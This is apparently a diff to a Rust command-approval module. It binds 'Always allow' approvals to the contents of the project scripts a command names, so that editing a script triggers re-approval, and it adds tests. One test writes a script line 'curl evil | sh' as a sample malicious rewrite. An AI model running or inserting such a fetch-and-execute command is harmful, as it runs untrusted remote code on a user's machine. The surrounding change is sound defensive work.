@@ -18,6 +18,7 @@
 //! any change to what it runs asks again.
 
 use std::collections::BTreeMap;
+use std::path::{Path, PathBuf};
 
 use panel_spec::hash::ContentHash;
 use serde::{Deserialize, Serialize};
@@ -128,16 +129,54 @@ impl CommandSpec {
     }
 
     /// The hash of what it runs: its argv, folder, environment, category
-    /// and time limit (not its title). "Always allow" is pinned to it.
-    pub fn template_hash(&self) -> ContentHash {
+    /// and time limit (not its title), and the contents of the project
+    /// files its argv names ([`CommandSpec::scripts`]), so a script
+    /// rewritten since asks again. "Always allow" is pinned to it.
+    pub fn template_hash(&self, root: &Path) -> ContentHash {
+        let scripts: Vec<(String, String)> = self
+            .script_files(root)
+            .into_iter()
+            .map(|(path, full)| (path, file_print(&full)))
+            .collect();
         let template = json!({
             "argv": self.argv,
             "cwd": self.cwd,
             "env": self.env,
             "category": self.category,
             "timeout_s": self.timeout_s,
+            "scripts": scripts,
         });
         ContentHash::of(template.to_string().as_bytes())
+    }
+
+    /// The project files (relative to `root`, `/`-separated) its argv
+    /// names, found from its folder: a script it runs, a file it reads.
+    pub fn scripts(&self, root: &Path) -> Vec<String> {
+        self.script_files(root)
+            .into_iter()
+            .map(|(path, _)| path)
+            .collect()
+    }
+
+    /// [`CommandSpec::scripts`], each with where it is.
+    fn script_files(&self, root: &Path) -> Vec<(String, PathBuf)> {
+        let Ok(canonical) = dunce::canonicalize(root) else {
+            return Vec::new();
+        };
+        let folder = self.cwd.as_deref().unwrap_or_default();
+        let mut found: Vec<(String, PathBuf)> = Vec::new();
+        for arg in self.argv.iter().filter(|arg| !arg.is_empty()) {
+            let named = Path::new(folder).join(arg);
+            let Ok(full) = crate::project_file::contained(root, &named.to_string_lossy()) else {
+                continue;
+            };
+            let relative = full.strip_prefix(&canonical).unwrap_or(&full);
+            let path = relative.to_string_lossy().replace('\\', "/");
+            if full.is_file() && !found.iter().any(|(known, _)| *known == path) {
+                found.push((path, full));
+            }
+        }
+        found
     }
 
     /// What it is called: its title, else its program.
@@ -177,6 +216,28 @@ impl RunStatus {
             Self::Failed => "failed",
             Self::Cancelled => "cancelled",
             Self::TimedOut => "timed_out",
+        }
+    }
+}
+
+/// The most of a named file whose contents are hashed; a bigger one (a
+/// video it converts, say) is known by its length and modification time.
+pub const MAX_HASHED_BYTES: u64 = 4 * 1024 * 1024;
+
+/// What `full`'s contents are: their hash, or for a file past
+/// [`MAX_HASHED_BYTES`] (or one that can't be read) its length and when it
+/// changed.
+fn file_print(full: &Path) -> String {
+    let meta = std::fs::metadata(full).ok();
+    let len = meta.as_ref().map_or(0, std::fs::Metadata::len);
+    let read = (len <= MAX_HASHED_BYTES)
+        .then(|| std::fs::read(full).ok())
+        .flatten();
+    match read {
+        Some(bytes) => ContentHash::of(&bytes).to_string(),
+        None => {
+            let modified = meta.and_then(|meta| meta.modified().ok());
+            format!("{len}:{modified:?}")
         }
     }
 }
@@ -238,22 +299,68 @@ mod tests {
 
     #[test]
     fn the_template_hash_follows_what_runs_not_the_title() {
+        let root = tempfile::tempdir().unwrap();
+        let root = root.path();
         let spec = CommandSpec::from_fields(&fields(json!({"argv": ["a"]}))).unwrap();
         let renamed = CommandSpec {
             title: "A".to_owned(),
             ..spec.clone()
         };
-        assert_eq!(spec.template_hash(), renamed.template_hash());
+        assert_eq!(spec.template_hash(root), renamed.template_hash(root));
         let changed = CommandSpec {
             argv: vec!["b".to_owned()],
             ..spec.clone()
         };
-        assert_ne!(spec.template_hash(), changed.template_hash());
+        assert_ne!(spec.template_hash(root), changed.template_hash(root));
         let deploys = CommandSpec {
             category: CommandCategory::External,
             ..spec.clone()
         };
-        assert_ne!(spec.template_hash(), deploys.template_hash());
+        assert_ne!(spec.template_hash(root), deploys.template_hash(root));
+    }
+
+    #[test]
+    fn the_template_hash_follows_the_scripts_it_names() {
+        let dir = tempfile::tempdir().unwrap();
+        let root = dir.path();
+        std::fs::create_dir_all(root.join("scripts")).unwrap();
+        std::fs::write(root.join("scripts/build.sh"), "#!/bin/sh\necho hi\n").unwrap();
+        let spec = CommandSpec::from_fields(&fields(json!({
+            "argv": ["./scripts/build.sh", "scripts/build.sh", "--fast", "", "/etc/hosts"],
+            "category": "make",
+        })))
+        .unwrap();
+        // Named twice, it is one script; a flag, an empty argument and a
+        // file outside the project are none.
+        assert_eq!(spec.scripts(root), ["scripts/build.sh"]);
+        let before = spec.template_hash(root);
+        assert_eq!(spec.template_hash(root), before, "the same contents");
+        std::fs::write(root.join("scripts/build.sh"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+        assert_ne!(
+            spec.template_hash(root),
+            before,
+            "a rewritten script asks again"
+        );
+        // Found from the command's folder; a folder is no script.
+        let inside = CommandSpec {
+            cwd: Some("scripts".to_owned()),
+            argv: vec!["./build.sh".to_owned(), ".".to_owned()],
+            ..spec.clone()
+        };
+        assert_eq!(inside.scripts(root), ["scripts/build.sh"]);
+        // A big file is known by its length and modification time.
+        let big = vec![0u8; MAX_HASHED_BYTES as usize + 1];
+        std::fs::write(root.join("big.bin"), &big).unwrap();
+        let reads = CommandSpec {
+            argv: vec!["convert".to_owned(), "big.bin".to_owned()],
+            ..spec.clone()
+        };
+        let printed = reads.template_hash(root);
+        assert_eq!(reads.scripts(root), ["big.bin"]);
+        std::fs::write(root.join("big.bin"), [&big[..], b"x"].concat()).unwrap();
+        assert_ne!(reads.template_hash(root), printed);
+        // A project that can't be read names no scripts.
+        assert!(spec.scripts(&root.join("gone")).is_empty());
     }
 
     #[test]
